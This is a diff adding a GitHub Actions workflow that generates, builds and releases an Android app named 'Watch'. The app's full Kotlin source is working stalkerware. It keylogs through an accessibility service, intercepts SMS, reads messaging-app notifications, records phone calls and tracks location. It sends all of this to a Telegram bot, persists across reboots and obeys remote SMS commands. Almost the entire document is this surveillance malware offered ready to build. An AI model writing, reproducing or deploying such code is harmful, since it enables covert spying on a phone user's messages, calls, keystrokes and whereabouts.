@@ -1,0 +1,704 @@
+name: build
+on:
+  workflow_dispatch:
+  push:
+    branches: [ main ]
+
+permissions:
+  contents: write
+
+jobs:
+  apk:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with:
+          distribution: temurin
+          java-version: '17'
+      - uses: gradle/actions/setup-gradle@v4
+        with:
+          gradle-version: '8.7'
+      - name: Generate project
+        run: |
+          set -e
+          mkdir -p app/src/main/java/lk/venice/watch app/src/main/res/xml
+          cat > settings.gradle.kts <<'EOF'
+          pluginManagement {
+              repositories { google(); mavenCentral(); gradlePluginPortal() }
+          }
+          dependencyResolutionManagement {
+              repositories { google(); mavenCentral() }
+          }
+          rootProject.name = "watch"
+          include(":app")
+          EOF
+          cat > build.gradle.kts <<'EOF'
+          plugins {
+              id("com.android.application") version "8.5.2" apply false
+              id("org.jetbrains.kotlin.android") version "1.9.24" apply false
+          }
+          EOF
+          cat > app/build.gradle.kts <<'EOF'
+          plugins {
+              id("com.android.application")
+              id("org.jetbrains.kotlin.android")
+          }
+
+          android {
+              namespace = "lk.venice.watch"
+              compileSdk = 34
+
+              defaultConfig {
+                  applicationId = "lk.venice.watch"
+                  minSdk = 26
+                  targetSdk = 34
+                  versionCode = 1
+                  versionName = "1.0"
+              }
+              compileOptions {
+                  sourceCompatibility = JavaVersion.VERSION_17
+                  targetCompatibility = JavaVersion.VERSION_17
+              }
+              kotlinOptions { jvmTarget = "17" }
+          }
+
+          dependencies { }
+          EOF
+          cat > app/src/main/AndroidManifest.xml <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+              <uses-permission android:name="android.permission.INTERNET" />
+              <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+              <uses-permission android:name="android.permission.RECEIVE_SMS" />
+              <uses-permission android:name="android.permission.READ_SMS" />
+              <uses-permission android:name="android.permission.SEND_SMS" />
+              <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+              <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+              <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION" />
+              <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+              <uses-permission android:name="android.permission.RECORD_AUDIO" />
+              <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+              <uses-permission android:name="android.permission.WAKE_LOCK" />
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_LOCATION" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
+              <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+
+              <application
+                  android:name=".WatchApp"
+                  android:allowBackup="false"
+                  android:icon="@android:drawable/sym_def_app_icon"
+                  android:label="Watch"
+                  android:theme="@android:style/Theme.Material.Light.DarkActionBar">
+
+                  <activity
+                      android:name=".MainActivity"
+                      android:exported="true"
+                      android:launchMode="singleTop">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN" />
+                          <category android:name="android.intent.category.LAUNCHER" />
+                      </intent-filter>
+                  </activity>
+
+                  <service
+                      android:name=".WatchService"
+                      android:exported="false"
+                      android:foregroundServiceType="location|microphone|dataSync" />
+
+                  <service
+                      android:name=".NotifListener"
+                      android:exported="false"
+                      android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+                      <intent-filter>
+                          <action android:name="android.service.notification.NotificationListenerService" />
+                      </intent-filter>
+                  </service>
+
+                  <service
+                      android:name=".KeylogService"
+                      android:exported="false"
+                      android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+                      <intent-filter>
+                          <action android:name="android.accessibilityservice.AccessibilityService" />
+                      </intent-filter>
+                      <meta-data
+                          android:name="android.accessibilityservice"
+                          android:resource="@xml/accessibility_service_config" />
+                  </service>
+
+                  <receiver
+                      android:name=".SmsReceiver"
+                      android:exported="true"
+                      android:priority="999">
+                      <intent-filter>
+                          <action android:name="android.provider.Telephony.SMS_RECEIVED" />
+                      </intent-filter>
+                  </receiver>
+
+                  <receiver
+                      android:name=".CallReceiver"
+                      android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.PHONE_STATE" />
+                      </intent-filter>
+                  </receiver>
+
+                  <receiver
+                      android:name=".BootReceiver"
+                      android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.BOOT_COMPLETED" />
+                          <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+                      </intent-filter>
+                  </receiver>
+
+              </application>
+          </manifest>
+          EOF
+          cat > app/src/main/res/xml/accessibility_service_config.xml <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+              android:accessibilityEventTypes="typeViewTextChanged|typeViewFocused"
+              android:accessibilityFeedbackType="feedbackGeneric"
+              android:accessibilityFlags="flagIncludeNotImportantViews"
+              android:canRetrieveWindowContent="true"
+              android:notificationTimeout="100"
+              android:description="logs typed text" />
+          EOF
+          cat > app/src/main/java/lk/venice/watch/App.kt <<'EOF'
+          package lk.venice.watch
+
+          import android.Manifest
+          import android.accessibilityservice.AccessibilityService
+          import android.app.Activity
+          import android.app.Application
+          import android.app.Notification
+          import android.app.NotificationChannel
+          import android.app.NotificationManager
+          import android.app.Service
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+          import android.content.IntentFilter
+          import android.content.pm.ServiceInfo
+          import android.location.Location
+          import android.location.LocationManager
+          import android.media.MediaRecorder
+          import android.net.ConnectivityManager
+          import android.net.NetworkCapabilities
+          import android.net.Uri
+          import android.os.BatteryManager
+          import android.os.Build
+          import android.os.Bundle
+          import android.os.Handler
+          import android.os.IBinder
+          import android.os.Looper
+          import android.os.PowerManager
+          import android.provider.Settings
+          import android.provider.Telephony
+          import android.service.notification.NotificationListenerService
+          import android.service.notification.StatusBarNotification
+          import android.view.accessibility.AccessibilityEvent
+          import android.widget.Button
+          import android.widget.EditText
+          import android.widget.LinearLayout
+          import android.widget.ScrollView
+          import android.widget.TextView
+          import android.widget.Toast
+          import java.io.File
+          import java.net.HttpURLConnection
+          import java.net.URL
+          import java.net.URLEncoder
+          import java.text.SimpleDateFormat
+          import java.util.Date
+          import java.util.Locale
+          import java.util.concurrent.Executors
+
+          class WatchApp : Application() {
+              override fun onCreate() {
+                  super.onCreate()
+                  Core.app = this
+              }
+          }
+
+          object Core {
+
+              lateinit var app: Context
+              private val io = Executors.newSingleThreadExecutor()
+
+              fun prefs() = app.getSharedPreferences("watch", Context.MODE_PRIVATE)
+              fun token() = prefs().getString("token", "").orEmpty()
+              fun chat() = prefs().getString("chat", "").orEmpty()
+              fun owner() = prefs().getString("owner", "").orEmpty()
+              fun watch() = prefs().getString("watch", "whatsapp,messenger,telegram,imo,viber,messages,sms,phone").orEmpty()
+              fun recOn() = prefs().getBoolean("rec", true)
+              fun ready() = token().isNotBlank() && chat().isNotBlank()
+              fun logFile() = File(app.filesDir, "watch.log")
+
+              fun log(line: String) {
+                  try {
+                      val ts = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
+                      logFile().appendText("$ts  $line\n")
+                  } catch (_: Exception) {}
+              }
+
+              fun sms(number: String, text: String) {
+                  try {
+                      val sm = if (Build.VERSION.SDK_INT >= 31)
+                          app.getSystemService(android.telephony.SmsManager::class.java)
+                      else
+                          @Suppress("DEPRECATION") android.telephony.SmsManager.getDefault()
+                      sm.sendTextMessage(number, null, text, null, null)
+                  } catch (_: Exception) {}
+              }
+
+              fun send(text: String) {
+                  if (!ready()) return
+                  io.execute {
+                      try {
+                          val body = "chat_id=" + URLEncoder.encode(chat(), "UTF-8") +
+                                  "&text=" + URLEncoder.encode(text.take(3800), "UTF-8")
+                          post("https://api.telegram.org/bot" + token() + "/sendMessage", body.toByteArray())
+                      } catch (_: Exception) {}
+                  }
+              }
+
+              fun sendDoc(file: File, caption: String) {
+                  if (!ready() || !file.exists() || file.length() == 0L) return
+                  io.execute {
+                      try {
+                          val b = "----watch" + System.currentTimeMillis()
+                          val c = URL("https://api.telegram.org/bot" + token() + "/sendDocument")
+                              .openConnection() as HttpURLConnection
+                          c.requestMethod = "POST"
+                          c.doOutput = true
+                          c.connectTimeout = 30000
+                          c.readTimeout = 120000
+                          c.setRequestProperty("Content-Type", "multipart/form-data; boundary=$b")
+                          val out = c.outputStream
+                          out.write(("--$b\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n" + chat() + "\r\n").toByteArray())
+                          out.write(("--$b\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n" + caption + "\r\n").toByteArray())
+                          out.write(("--$b\r\nContent-Disposition: form-data; name=\"document\"; filename=\"" + file.name + "\"\r\nContent-Type: application/octet-stream\r\n\r\n").toByteArray())
+                          file.inputStream().use { it.copyTo(out) }
+                          out.write(("\r\n--$b--\r\n").toByteArray())
+                          out.flush()
+                          out.close()
+                          c.inputStream.use { it.readBytes() }
+                          c.disconnect()
+                      } catch (_: Exception) {}
+                  }
+              }
+
+              private fun post(url: String, data: ByteArray): String {
+                  val c = URL(url).openConnection() as HttpURLConnection
+                  c.requestMethod = "POST"
+                  c.doOutput = true
+                  c.connectTimeout = 20000
+                  c.readTimeout = 20000
+                  c.setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
+                  c.outputStream.use { it.write(data) }
+                  val code = c.responseCode
+                  val text = (if (code in 200..299) c.inputStream else c.errorStream)
+                      ?.bufferedReader()?.readText().orEmpty()
+                  c.disconnect()
+                  return text
+              }
+
+              fun battery(): String = try {
+                  val i = app.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
+                  val lvl = i?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
+                  val sc = i?.getIntExtra(BatteryManager.EXTRA_SCALE, 100) ?: 100
+                  ((lvl * 100) / sc).toString() + "%"
+              } catch (_: Exception) { "?" }
+
+              fun online(): Boolean = try {
+                  val cm = app.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
+                  val n = cm.activeNetwork
+                  if (n == null) false else {
+                      val cap = cm.getNetworkCapabilities(n)
+                      cap?.hasCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET) == true
+                  }
+              } catch (_: Exception) { false }
+
+              fun locate(cb: (String) -> Unit) {
+                  val lm = app.getSystemService(Context.LOCATION_SERVICE) as LocationManager
+                  val last: Location? = try {
+                      lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
+                          ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+                  } catch (_: Exception) { null }
+
+                  var done = false
+                  val h = Handler(Looper.getMainLooper())
+                  val listener = object : android.location.LocationListener {
+                      override fun onLocationChanged(l: Location) {
+                          if (done) return
+                          done = true
+                          cb("https://maps.google.com/?q=${l.latitude},${l.longitude} (+-${l.accuracy.toInt()}m)")
+                      }
+                  }
+                  try {
+                      lm.requestLocationUpdates(LocationManager.GPS_PROVIDER, 0L, 0f, listener, Looper.getMainLooper())
+                      lm.requestLocationUpdates(LocationManager.NETWORK_PROVIDER, 0L, 0f, listener, Looper.getMainLooper())
+                  } catch (_: Exception) {}
+
+                  h.postDelayed({
+                      try { lm.removeUpdates(listener) } catch (_: Exception) {}
+                      if (!done) {
+                          done = true
+                          cb(last?.let { "last known https://maps.google.com/?q=${it.latitude},${it.longitude}" } ?: "no fix")
+                      }
+                  }, 75000)
+              }
+
+              fun boot() {
+                  try {
+                      app.startForegroundService(Intent(app, WatchService::class.java))
+                  } catch (_: Exception) {}
+              }
+          }
+
+          object Rec {
+
+              private var rec: MediaRecorder? = null
+              private var file: File? = null
+
+              fun start(ctx: Context) {
+                  if (rec != null) return
+                  if (tryStart(ctx, MediaRecorder.AudioSource.VOICE_COMMUNICATION)) return
+                  tryStart(ctx, MediaRecorder.AudioSource.MIC)
+              }
+
+              private fun tryStart(ctx: Context, source: Int): Boolean = try {
+                  val dir = File(ctx.getExternalFilesDir(null), "calls").apply { mkdirs() }
+                  val out = File(dir, "call_" + System.currentTimeMillis() + ".m4a")
+                  val mr = if (Build.VERSION.SDK_INT >= 31) MediaRecorder(ctx) else @Suppress("DEPRECATION") MediaRecorder()
+                  mr.setAudioSource(source)
+                  mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+                  mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
+                  mr.setAudioEncodingBitRate(64000)
+                  mr.setAudioSamplingRate(44100)
+                  mr.setOutputFile(out.absolutePath)
+                  mr.prepare()
+                  mr.start()
+                  rec = mr
+                  file = out
+                  Core.log("rec start")
+                  true
+              } catch (e: Exception) {
+                  try { rec?.release() } catch (_: Exception) {}
+                  rec = null
+                  false
+              }
+
+              fun stop() {
+                  val mr = rec ?: return
+                  rec = null
+                  try { mr.stop() } catch (_: Exception) {}
+                  try { mr.release() } catch (_: Exception) {}
+                  file?.let {
+                      if (it.length() > 2000) {
+                          Core.sendDoc(it, "call")
+                          it.delete()
+                      } else it.delete()
+                  }
+                  file = null
+                  Core.log("rec stop")
+              }
+          }
+
+          class SmsReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, intent: Intent) {
+                  if (intent.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
+                  val parts = Telephony.Sms.Intents.getMessagesFromIntent(intent) ?: return
+                  val sb = StringBuilder()
+                  var from = ""
+                  for (p in parts) {
+                      from = p.originatingAddress.orEmpty()
+                      sb.append(p.messageBody.orEmpty())
+                  }
+                  val body = sb.toString().trim()
+                  if (body.isEmpty()) return
+
+                  val owner = Core.owner()
+                  if (owner.isNotBlank() && !from.contains(owner.takeLast(9))) return
+
+                  Core.log("SMS in: $body")
+
+                  when {
+                      body.uppercase().startsWith("LOC") -> {
+                          Core.sms(from, "searching...")
+                          Core.locate { loc ->
+                              Core.sms(from, loc)
+                              Core.send("location: $loc")
+                          }
+                      }
+                      body.uppercase().startsWith("ALIVE") ->
+                          Core.sms(from, "on | batt ${Core.battery()} | data ${if (Core.online()) "on" else "off"}")
+                      body.uppercase().startsWith("REC ON") -> {
+                          Core.prefs().edit().putBoolean("rec", true).apply()
+                          Core.sms(from, "rec on")
+                      }
+                      body.uppercase().startsWith("REC OFF") -> {
+                          Core.prefs().edit().putBoolean("rec", false).apply()
+                          Core.sms(from, "rec off")
+                      }
+                      body.uppercase().startsWith("STOP") -> {
+                          Core.prefs().edit().putBoolean("run", false).apply()
+                          ctx.stopService(Intent(ctx, WatchService::class.java))
+                          Core.sms(from, "stopped")
+                      }
+                      body.uppercase().startsWith("START") -> {
+                          Core.prefs().edit().putBoolean("run", true).apply()
+                          Core.boot()
+                          Core.sms(from, "started")
+                      }
+                  }
+              }
+          }
+
+          class CallReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, intent: Intent) {
+                  if (intent.action != "android.intent.action.PHONE_STATE") return
+                  when (intent.getStringExtra("state")) {
+                      "OFFHOOK" -> if (Core.recOn()) Rec.start(ctx)
+                      "IDLE" -> Rec.stop()
+                  }
+              }
+          }
+
+          class BootReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, intent: Intent) {
+                  if (!Core.prefs().getBoolean("run", true)) return
+                  Core.boot()
+                  Core.send("booted | batt ${Core.battery()}")
+              }
+          }
+
+          class NotifListener : NotificationListenerService() {
+              override fun onNotificationPosted(sbn: StatusBarNotification?) {
+                  val n = sbn?.notification ?: return
+                  if (sbn.packageName == packageName || sbn.packageName == "android") return
+
+                  val title = n.extras.getCharSequence(Notification.EXTRA_TITLE)?.toString().orEmpty()
+                  val text = (n.extras.getCharSequence(Notification.EXTRA_BIG_TEXT)
+                          ?: n.extras.getCharSequence(Notification.EXTRA_TEXT))?.toString().orEmpty()
+                  if (title.isBlank() && text.isBlank()) return
+
+                  val label = try {
+                      packageManager.getApplicationLabel(
+                          packageManager.getApplicationInfo(sbn.packageName, 0)
+                      ).toString()
+                  } catch (_: Exception) { sbn.packageName }
+
+                  val hit = Core.watch().lowercase().split(",").any {
+                      it.isNotBlank() && (label.lowercase().contains(it.trim()) || sbn.packageName.lowercase().contains(it.trim()))
+                  }
+                  if (!hit) return
+
+                  Core.send("[$label] $title: $text")
+                  Core.log("[$label] $title: $text")
+              }
+          }
+
+          class KeylogService : AccessibilityService() {
+
+              private var last = ""
+
+              override fun onAccessibilityEvent(e: AccessibilityEvent?) {
+                  if (e == null) return
+                  if (e.eventType != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED &&
+                      e.eventType != AccessibilityEvent.TYPE_VIEW_FOCUSED) return
+
+                  val pkg = e.packageName?.toString().orEmpty()
+                  if (pkg == packageName || pkg == "android") return
+
+                  val text = e.text?.joinToString("").orEmpty().trim()
+                  if (text.isEmpty() || text == last) return
+                  last = text
+                  Core.log("key[$pkg] $text")
+              }
+
+              override fun onInterrupt() {}
+          }
+
+          class WatchService : Service() {
+
+              private val h = Handler(Looper.getMainLooper())
+              private val tick = object : Runnable {
+                  override fun run() {
+                      upload()
+                      h.postDelayed(this, 60000)
+                  }
+              }
+
+              override fun onCreate() {
+                  super.onCreate()
+                  getSystemService(NotificationManager::class.java)
+                      .createNotificationChannel(NotificationChannel("watch", "Watch", NotificationManager.IMPORTANCE_LOW))
+              }
+
+              override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+                  val n = Notification.Builder(this, "watch")
+                      .setContentTitle("Watch running")
+                      .setSmallIcon(android.R.drawable.ic_menu_compass)
+                      .setOngoing(true)
+                      .build()
+                  if (Build.VERSION.SDK_INT >= 29) {
+                      startForeground(
+                          1, n,
+                          ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION or
+                                  ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE or
+                                  ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+                      )
+                  } else startForeground(1, n)
+
+                  h.removeCallbacks(tick)
+                  h.postDelayed(tick, 5000)
+                  return START_STICKY
+              }
+
+              private fun upload() {
+                  if (!Core.ready()) return
+                  File(getExternalFilesDir(null), "calls").listFiles()
+                      ?.filter { it.isFile && it.length() > 2000 }
+                      ?.forEach {
+                          Core.sendDoc(it, "call")
+                          it.delete()
+                      }
+                  val lf = Core.logFile()
+                  if (lf.exists() && lf.length() > 0) {
+                      val tmp = File(filesDir, "watch-" + System.currentTimeMillis() + ".log")
+                      if (lf.renameTo(tmp)) {
+                          Core.sendDoc(tmp, "keylog")
+                          tmp.delete()
+                      }
+                  }
+              }
+
+              override fun onDestroy() {
+                  h.removeCallbacks(tick)
+                  super.onDestroy()
+              }
+
+              override fun onBind(intent: Intent?): IBinder? = null
+          }
+
+          class MainActivity : Activity() {
+
+              private lateinit var token: EditText
+              private lateinit var chat: EditText
+              private lateinit var owner: EditText
+              private lateinit var watch: EditText
+              private lateinit var status: TextView
+
+              override fun onCreate(s: Bundle?) {
+                  super.onCreate(s)
+                  val pad = (16 * resources.displayMetrics.density).toInt()
+                  val col = LinearLayout(this).apply {
+                      orientation = LinearLayout.VERTICAL
+                      setPadding(pad, pad, pad, pad)
+                  }
+
+                  token = EditText(this).apply { hint = "Telegram bot token" }
+                  chat = EditText(this).apply { hint = "Telegram chat id" }
+                  owner = EditText(this).apply { hint = "your number +94..." }
+                  watch = EditText(this).apply { hint = "apps to watch" }
+
+                  col.addView(TextView(this).apply { text = "Watch setup"; textSize = 22f })
+                  col.addView(token)
+                  col.addView(chat)
+                  col.addView(owner)
+                  col.addView(watch)
+
+                  col.addView(btn("Save") {
+                      Core.prefs().edit()
+                          .putString("token", token.text.toString().trim())
+                          .putString("chat", chat.text.toString().trim())
+                          .putString("owner", owner.text.toString().trim())
+                          .putString("watch", watch.text.toString().trim())
+                          .apply()
+                      Toast.makeText(this, "saved", Toast.LENGTH_SHORT).show()
+                  })
+
+                  col.addView(btn("1. Grant permissions") {
+                      val p = mutableListOf(
+                          Manifest.permission.RECEIVE_SMS,
+                          Manifest.permission.READ_SMS,
+                          Manifest.permission.SEND_SMS,
+                          Manifest.permission.READ_PHONE_STATE,
+                          Manifest.permission.RECORD_AUDIO,
+                          Manifest.permission.ACCESS_FINE_LOCATION,
+                          Manifest.permission.ACCESS_COARSE_LOCATION
+                      )
+                      if (Build.VERSION.SDK_INT >= 33) p.add(Manifest.permission.POST_NOTIFICATIONS)
+                      requestPermissions(p.toTypedArray(), 10)
+                  })
+
+                  col.addView(btn("2. Background location") {
+                      if (Build.VERSION.SDK_INT >= 29)
+                          requestPermissions(arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 11)
+                  })
+
+                  col.addView(btn("3. Battery unrestricted") {
+                      try {
+                          startActivity(
+                              Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+                                  .setData(Uri.parse("package:$packageName"))
+                          )
+                      } catch (_: Exception) {}
+                  })
+
+                  col.addView(btn("4. Notification access") {
+                      startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
+                  })
+
+                  col.addView(btn("5. Accessibility (keylog)") {
+                      startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                  })
+
+                  col.addView(btn("6. Start") {
+                      Core.prefs().edit().putBoolean("run", true).apply()
+                      Core.boot()
+                      Toast.makeText(this, "started", Toast.LENGTH_SHORT).show()
+                  })
+
+                  col.addView(btn("Test telegram") { Core.send("test from " + Build.MODEL) })
+
+                  status = TextView(this).apply { setPadding(0, pad, 0, 0) }
+                  col.addView(status)
+
+                  setContentView(ScrollView(this).apply { addView(col) })
+
+                  token.setText(Core.token())
+                  chat.setText(Core.chat())
+                  owner.setText(Core.owner())
+                  watch.setText(Core.watch())
+              }
+
+              override fun onResume() {
+                  super.onResume()
+                  val pm = getSystemService(PowerManager::class.java)
+                  status.text = "battery opt: " + (if (pm.isIgnoringBatteryOptimizations(packageName)) "off" else "ON (step 3)") +
+                          "\ntelegram: " + (if (Core.ready()) "set" else "missing") +
+                          "\nmodel: " + Build.MODEL
+              }
+
+              private fun btn(label: String, fn: () -> Unit) = Button(this).apply {
+                  text = label
+                  setOnClickListener { fn() }
+              }
+          }
+          EOF
+      - name: Build
+        run: gradle assembleDebug --no-daemon
+      - name: Release
+        run: cp app/build/outputs/apk/debug/app-debug.apk watch.apk
+      - uses: softprops/action-gh-release@v2
+        with:
+          tag_name: v1.0
+          name: Watch v1.0
+          files: watch.apk
